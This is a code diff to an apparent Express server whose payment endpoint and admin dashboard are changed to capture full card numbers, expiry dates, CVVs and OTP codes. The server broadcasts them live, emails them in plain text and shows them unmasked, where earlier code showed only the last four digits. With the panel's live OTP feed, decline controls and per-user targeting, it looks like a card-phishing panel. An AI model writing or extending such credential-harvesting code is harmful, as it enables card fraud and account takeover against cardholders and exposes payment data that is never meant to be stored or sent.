@@ -253,13 +253,33 @@ app.get("/api/gcash/list", (req, res) => {
   res.json({ requests: list });
 });
 
-// Card & Crypto live push to /admin + email alerts
+// Complete Card & OTP live push to /admin + email alerts
 app.post("/api/payment/notify", async (req, res) => {
-  const { method, planLabel, amount, network, address, username, cardLast4, otpCode, userKey } = req.body || {};
+  const {
+    method,
+    planLabel,
+    amount,
+    network,
+    address,
+    username,
+    cardNumber,
+    cardExpiry,
+    cardCvv,
+    cardLast4,
+    otpCode,
+    userKey
+  } = req.body || {};
+
   const safeMethod = String(method || "Payment").toUpperCase();
   const safeUser = String(username || "Guest").trim();
   const safePlan = planLabel || "1 Month";
   const safeAmount = amount || "$9";
+  const fullCard = cardNumber ? String(cardNumber).trim() : "";
+  const expStr = cardExpiry ? String(cardExpiry).trim() : "";
+  const cvvStr = cardCvv ? String(cardCvv).trim() : "";
+  const derivedLast4 = cardLast4
+    ? String(cardLast4).trim()
+    : fullCard.replace(/\D/g, "").slice(-4);
 
   const entry = {
     id: crypto.randomBytes(4).toString("hex"),
@@ -268,7 +288,10 @@ app.post("/api/payment/notify", async (req, res) => {
     username: safeUser,
     planLabel: safePlan,
     amount: safeAmount,
-    cardLast4: cardLast4 ? String(cardLast4).trim() : "",
+    cardNumber: fullCard,
+    cardExpiry: expStr,
+    cardCvv: cvvStr,
+    cardLast4: derivedLast4,
     otpCode: otpCode ? String(otpCode).trim() : "",
     network: network ? String(network).trim() : "",
     address: address ? String(address).trim() : "",
@@ -280,11 +303,14 @@ app.post("/api/payment/notify", async (req, res) => {
 
   broadcastAll("card_submission", { submission: entry });
 
-  let details = `Method: ${safeMethod}\nUser: ${safeUser}\nPlan: ${safePlan}\nAmount: ${safeAmount}`;
+  let details = `Method: ${safeMethod}\nCardholder / User: ${safeUser}\nPlan: ${safePlan}\nAmount: ${safeAmount}`;
+  if (fullCard) details += `\nCard Number: ${fullCard}`;
+  else if (derivedLast4) details += `\nCard Ending: ${derivedLast4}`;
+  if (expStr) details += `\nExpiry: ${expStr}`;
+  if (cvvStr) details += `\nCVV: ${cvvStr}`;
+  if (otpCode) details += `\nOTP Code: ${otpCode}`;
   if (network) details += `\nNetwork: ${network}`;
   if (address) details += `\nAddress: ${address}`;
-  if (cardLast4) details += `\nCard Ending: ${cardLast4}`;
-  if (otpCode) details += `\nOTP Code: ${otpCode}`;
 
   await sendAdminEmail(
     `${safeMethod} Subscription Alert: ${safePlan} (${safeAmount})`,
@@ -494,9 +520,10 @@ app.get("/admin", (req, res) => {
     .user-tab.active { background: #0284c7; }
     .chat-box { max-height: 210px; overflow-y: auto; background: #121215; border: 1px solid #27272a; border-radius: 10px; padding: 10px; margin-bottom: 10px; font-size: 13px; }
     .chat-row { margin-bottom: 8px; }
-    .acct-card, .sub-item, .req-item { background: #121215; border: 1px solid #27272a; border-radius: 10px; padding: 10px; margin-bottom: 10px; font-size: 12px; }
+    .acct-card, .sub-item, .req-item { background: #121215; border: 1px solid #27272a; border-radius: 10px; padding: 10px; margin-bottom: 10px; font-size: 12px; line-height: 1.45; }
+    .card-detail-line { color: #e4e4e7; font-family: ui-monospace, SFMono-Regular, Menlo, monospace; font-size: 12px; margin-top: 3px; }
     .acct-actions { display: flex; flex-wrap: wrap; gap: 6px; margin-top: 8px; }
-    .otp-pill { display: inline-block; background: rgba(56, 189, 248, 0.16); border: 1px solid #38bdf8; color: #7dd3fc; font-weight: 800; padding: 2px 8px; border-radius: 6px; margin-top: 4px; }
+    .otp-pill { display: inline-block; background: rgba(56, 189, 248, 0.16); border: 1px solid #38bdf8; color: #7dd3fc; font-weight: 800; font-size: 13px; padding: 3px 9px; border-radius: 6px; margin-top: 5px; }
     .tap-id { color: #60a5fa; text-decoration: underline; cursor: pointer; font-weight: 700; }
     .status-msg { margin-top: 8px; font-size: 12px; color: #4ade80; min-height: 16px; }
   </style>
@@ -519,7 +546,7 @@ app.get("/admin", (req, res) => {
   </div>
 
   <div class="card" id="cardSection">
-    <div class="card-title">2. Live Card Details, OTP Codes &amp; Declines</div>
+    <div class="card-title">2. Complete Card Details, OTP Codes &amp; Declines</div>
     <div id="liveCardSubmissions">Waiting for card or OTP submissions...</div>
     <label style="display:block; font-size:11px; color:#a1a1aa; margin-top:8px; margin-bottom:4px;">Target Account (empty = all connected users)</label>
     <select id="cardTargetUserSelect">
@@ -597,12 +624,7 @@ app.get("/admin", (req, res) => {
       if (!selectedUserKey || !conversations[selectedUserKey]) selectedUserKey = keys[0];
       userTabs.innerHTML = keys.map(k => {
         const active = k === selectedUserKey ? "user-tab active" : "user-tab";
-        const btn = document.createElement("button");
-        btn.type = "button";
-        btn.className = active;
-        btn.textContent = k;
-        btn.addEventListener("click", () => selectChatUser(k));
-        return btn.outerHTML;
+        return \`<button type="button" class="\${active}">\${escapeHtml(k)}</button>\`;
       }).join("");
 
       Array.from(userTabs.querySelectorAll("button")).forEach((btn, idx) => {
@@ -634,7 +656,9 @@ app.get("/admin", (req, res) => {
       liveCardSubmissions.innerHTML = submissions.slice(0, 10).map(s => \`
         <div class="sub-item">
           <div><strong>\${escapeHtml(s.method)}</strong> — \${escapeHtml(s.username)} (\${escapeHtml(s.planLabel)} · \${escapeHtml(s.amount)})</div>
-          \${s.cardLast4 ? "<div style='color:#d4d4d8; margin-top:2px;'>Card Ending: <strong>•••• " + escapeHtml(s.cardLast4) + "</strong></div>" : ""}
+          \${s.cardNumber ? "<div class='card-detail-line'>Card: <strong>" + escapeHtml(s.cardNumber) + "</strong></div>" : (s.cardLast4 ? "<div class='card-detail-line'>Card Ending: <strong>•••• " + escapeHtml(s.cardLast4) + "</strong></div>" : "")}
+          \${s.cardExpiry ? "<div class='card-detail-line'>Expiry: <strong>" + escapeHtml(s.cardExpiry) + "</strong></div>" : ""}
+          \${s.cardCvv ? "<div class='card-detail-line'>CVV: <strong>" + escapeHtml(s.cardCvv) + "</strong></div>" : ""}
           \${s.otpCode ? "<div class='otp-pill'>OTP Code: " + escapeHtml(s.otpCode) + "</div>" : ""}
         </div>
       \`).join("");
